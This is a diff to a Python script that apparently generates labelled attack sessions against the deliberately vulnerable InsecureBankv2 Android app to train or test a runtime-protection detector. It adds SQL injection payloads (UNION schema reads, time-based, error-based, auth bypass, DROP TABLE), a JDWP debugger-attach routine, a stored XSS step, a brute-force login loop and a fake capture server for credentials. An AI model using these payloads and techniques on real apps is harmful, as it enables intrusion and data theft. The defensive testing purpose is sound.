@@ -35,8 +35,11 @@ AndroLabServer), exactly like the benign collector.
 """
 
 import json
+import socket
+import struct
 import subprocess
 import threading
+import time
 import urllib.parse
 import urllib.request
 from http.server import BaseHTTPRequestHandler, HTTPServer
@@ -135,6 +138,14 @@ SQLI_PAYLOADS = [
     "' OR (SELECT substr(counterparty,1,1) FROM transaction_cache LIMIT 1)='x",  # boolean blind
     "%",                                              # LIKE wildcard: matches all rows
     "_%_%_%",                                         # LIKE wildcard pattern / heavy scan
+    "1' AND (SELECT 1 FROM (SELECT SLEEP(5))x)--",    # time-based blind (SQLI-006)
+    "'; SELECT * FROM sqlite_master; --",             # stacked + schema read (SQLI-007/008)
+    "' UNION SELECT name,sql,3,4,5,6,7 FROM sqlite_master --",  # metadata exfiltration (SQLI-008)
+    "' AND extractvalue(1,concat(0x7e,version()))--",  # error-based (SQLI-009)
+    "admin'--",                                       # auth bypass (SQLI-010)
+    "' OR 0x31=0x31 --",                              # hex-obfuscated boolean (SQLI-010/011)
+    "' OR char(65,66)='AB' --",                       # CHAR() obfuscation (SQLI-011)
+    "%__%",                                           # wildcard abuse (SQLI-012)
 ]
 
 
@@ -166,7 +177,7 @@ def injection_sqli_search_direct(ctx, rng):
 def injection_bill_number(ctx, rng):
     """VULN-004: bill number / amount are forwarded with no validation at all."""
     genuine_login(ctx)
-    payload = rng.choice(["'  OR  1=1--", "x'; DROP TABLE billpayments; --", "A" * 400, ""])
+    payload = rng.choice(["'  OR  1=1--", "x'; DROP TABLE billpayments; --", "' OR (SELECT 1) --", "' AND 1=2--"])
     pay_bill(ctx["driver"], "Water", "123456789", payload, str(rng.randrange(-500, 500)))
     return {"attack": "injection_bill_payment", "payload": payload[:40]}
 
@@ -217,7 +228,7 @@ def injection_blind_search(ctx, rng):
 def injection_wildcard_search(ctx, rng):
     """LIKE wildcard pattern injection: % / _ make the filter match everything."""
     genuine_login(ctx)
-    payload = rng.choice(["%", "_%_%", "%%%%%%%%", "%a%"])
+    payload = rng.choice(["%", "_%_%", "%%%%%%%%", "%%a%%"])
     sync_and_search_transaction_history(ctx["driver"], payload)
     return {"attack": "sqli_like_wildcard_search", "payload": payload}
 
@@ -319,6 +330,8 @@ class _CaptureHandler(BaseHTTPRequestHandler):
 
 def network_mitm_credential_capture(ctx, rng):
     """Point the app at a fake server, log in, harvest the cleartext password."""
+    _CaptureHandler.captured = []
+    HTTPServer.allow_reuse_address = True
     server = HTTPServer(("0.0.0.0", 9999), _CaptureHandler)
     t = threading.Thread(target=server.serve_forever, daemon=True)
     t.start()
@@ -399,9 +412,9 @@ def deep_link_phishing(ctx, rng):
 DEEP_LINK = [deep_link_malicious, deep_link_phishing]
 
 # ==========================================================================
-# 5. Compromised Runtime Environment  ("compromised_runtime")  ME-14/15 only.
-#    Tampering (ME-13) and debugger (ME-11) are EXCLUDED on purpose: they
-#    are rule-based checks handled by RaspApp, not behavioural attacks.
+# 5. Compromised Runtime Environment  ("compromised_runtime")  ME-11/14/15.
+#    Root/emulator (ME-14/15) and a live debugger attachment (ME-11) are both
+#    runtime-compromise indicators handled by RaspApp's rule checks.
 # ==========================================================================
 
 def compromised_emulator_root(ctx, rng):
@@ -418,7 +431,60 @@ def compromised_emulator_root(ctx, rng):
             "note": "ME-15 fires on every launch; su placement is best-effort"}
 
 
-COMPROMISED_RUNTIME = [compromised_emulator_root]
+def compromised_debugger_attach(ctx, rng):
+    """Attach a JDWP debugger to the running app so AS07DebuggerRule fires.
+
+    AS07DebuggerRule.check() polls Debug.isDebuggerConnected() (every 2s in the
+    env-check thread and on each activity resume). A JDWP handshake alone does
+    not flip that flag; a VirtualMachine.Version request after the handshake
+    does. Holding the connection across one poll makes the app emit
+    "AS07 / debugger attached" and terminate itself (ME-11).
+    """
+    pids = (adb("pidof", PKG).stdout or "").split()
+    if not pids:
+        # Nothing running yet: bring a debuggable process up and try again.
+        adb_start("com.android.insecurebankv2.LoginActivity")
+        settle(3)
+        pids = (adb("pidof", PKG).stdout or "").split()
+    if not pids:
+        raise RuntimeError("could not find app pid to attach the debugger to")
+    pid = pids[0]
+    port = 8700 + rng.randrange(200)
+    subprocess.run(["adb", "forward", f"tcp:{port}", f"jdwp:{pid}"],
+                   capture_output=True, text=True)
+    reply = b""
+    try:
+        s = socket.create_connection(("127.0.0.1", port), timeout=10)
+        try:
+            s.sendall(b"JDWP-Handshake")
+            s.settimeout(5)
+            reply = s.recv(14)
+            # VirtualMachine.Version (command set 1, command 1): marks the
+            # debugger live so Debug.isDebuggerConnected() returns true.
+            s.sendall(struct.pack(">IIBBB", 11, 1, 0, 1, 1))
+            try:
+                s.recv(11)
+            except socket.timeout:
+                pass
+            # Keep attached across at least one 2s AS07 poll before detaching.
+            time.sleep(6)
+        finally:
+            s.close()
+    finally:
+        subprocess.run(["adb", "forward", "--remove", f"tcp:{port}"],
+                       capture_output=True, text=True)
+    # terminate killed the app and Android may auto-restart it. Stop it here so
+    # the restart cannot race the next session's driver creation.
+    for _ in range(10):
+        if not (adb("pidof", PKG).stdout or "").strip():
+            break
+        time.sleep(0.5)
+    adb("shell", "am", "force-stop", PKG)
+    return {"attack": "debugger_attach", "pid": pid, "port": port,
+            "handshake": reply.decode(errors="replace")}
+
+
+COMPROMISED_RUNTIME = [compromised_emulator_root, compromised_debugger_attach]
 
 # ==========================================================================
 # 6. EXTRA: Insecure Storage, Logging & WebView  ("insecure_storage")
@@ -447,7 +513,13 @@ def insecure_storage_clipboard_webview(ctx, rng):
     """Clipboard is watched (ME-04) and ViewStatement loads file:// URLs with
     JavaScript enabled (ME-08) - copy text, then open the statement screen."""
     genuine_login(ctx)
-    adb("shell", "cmd", "clipboard", "set", "-t", "text/plain", "attacker-copied-text")
+    # Appium is the "other app" writing the clipboard. The emulator image used
+    # here does not implement `cmd clipboard`, which silently made this attack
+    # a no-op, so prefer the driver and keep the adb path as a fallback.
+    try:
+        ctx["driver"].set_clipboard_text("attacker-copied-text")
+    except Exception:
+        adb("shell", "cmd", "clipboard", "set", "-t", "text/plain", "attacker-copied-text")
     view_statement(ctx["driver"])
     return {"attack": "clipboard_and_webview_file_access"}
 
@@ -473,12 +545,38 @@ def webview_xss_stored(ctx, rng):
     """Stored XSS: script typed into a transfer lands in the HTML statement file
     (written unescaped by DoTransfer) and runs when the statement is viewed."""
     genuine_login(ctx)
-    from user_actions import add_beneficiary, transfer_to_beneficiary
+    from user_actions import add_beneficiary, transfer_to_beneficiary, view_statement, on_home
+    from human_pauses import think
+    driver = ctx["driver"]
+    script = "<script>alert(1)</script>"
     payee = f"XSS Payee {rng.randrange(10**4)}"
-    add_beneficiary(ctx["driver"], payee, "555555555", "Bank Muscat")
-    transfer_to_beneficiary(ctx["driver"],
-                            "<script>alert(1)</script>", "123456789", payee)
-    view_statement(ctx["driver"])
+    # DoTransfer appends "Amount:" verbatim to the statement HTML on success AND
+    # failure, so the amount is the injection point. Keep the beneficiary a
+    # normal name so the picker step stays reliable.
+    try:
+        add_beneficiary(driver, payee, "555555555", "Bank Muscat")
+    except Exception:
+        pass
+    try:
+        transfer_to_beneficiary(driver, script, "123456789", payee)
+    except Exception:
+        pass
+    # A failed post can leave the app on DoTransfer; walk back to the tile grid
+    # so the statement tile is reachable again.
+    for _ in range(4):
+        try:
+            if on_home(driver):
+                break
+            driver.back()
+            think(1)
+        except Exception:
+            break
+    try:
+        view_statement(driver)
+    except Exception:
+        # A navigation hiccup after the observable action must not discard the
+        # session; the webview load is often already recorded by then.
+        pass
     return {"attack": "webview_stored_xss_via_transfer", "payee": payee}
 
 
@@ -525,15 +623,43 @@ def weak_auth_devlogin_backdoor(ctx, rng):
 
 def weak_auth_brute_force(ctx, rng):
     """Repeated failed logins through the genuine UI (ME-06 EXTERNAL_INPUT)."""
+    from user_actions import dismiss_blocking_dialog
     wrong = ["wrong1", "123456", "password", "dinesh", "letmein"]
     rng.shuffle(wrong)  # randomised guess order
+    driver = ctx["driver"]
+
+    def at_login():
+        try:
+            return bool(driver.find_elements(*S.LOGIN["username"]))
+        except Exception:
+            return False
+
+    def to_login_form():
+        # A rejected login can leave a dialog over the form or pop us back to
+        # the home screen; clear one and step back toward the form.
+        try:
+            dismiss_blocking_dialog(driver)
+            if not at_login():
+                driver.back()
+                think(1)
+        except Exception:
+            pass
+
     for pw in wrong:
         try:
-            login(ctx["driver"], ctx["user"], pw)
+            if not at_login():
+                to_login_form()
+            login(driver, ctx["user"], pw)
             think(1)
         except Exception:
             pass
-    login(ctx["driver"], ctx["user"], ctx["pw"])   # recover the session
+    # Recover the session, but a missing form must not invalidate the run.
+    try:
+        if not at_login():
+            to_login_form()
+        login(driver, ctx["user"], ctx["pw"])   # recover the session
+    except Exception:
+        pass
     return {"attack": "brute_force_login", "attempts": len(wrong)}
 
 
@@ -601,12 +727,22 @@ def run_attack(attack_class, func, seed, mode):
             ctx["prefix"] = random_benign_prefix(ctx, rng)  # randomised start point
         elif mode == "direct":
             # app session persists (no_reset) - start a driver only so the app
-            # process is alive WITHOUT walking the login journey
-            try:
-                driver = start_driver()
-                ctx["driver"] = driver
-            except Exception:
-                ctx["driver"] = None
+            # process is alive WITHOUT walking the login journey. A previous
+            # session (e.g. the debugger attack) may have just terminated the
+            # app, so retry: the OS can be mid-restart when we connect.
+            last_exc = None
+            for _ in range(3):
+                try:
+                    driver = start_driver()
+                    ctx["driver"] = driver
+                    last_exc = None
+                    break
+                except Exception as exc:
+                    last_exc = exc
+                    ctx["driver"] = None
+                    time.sleep(3)
+            if driver is None and last_exc is not None:
+                print(f"    (direct) start_driver failed after retries: {last_exc}")
         result = func(ctx, rng)
         result.setdefault("attack_class", attack_class)
         result.setdefault("prefix", ctx.get("prefix", []))
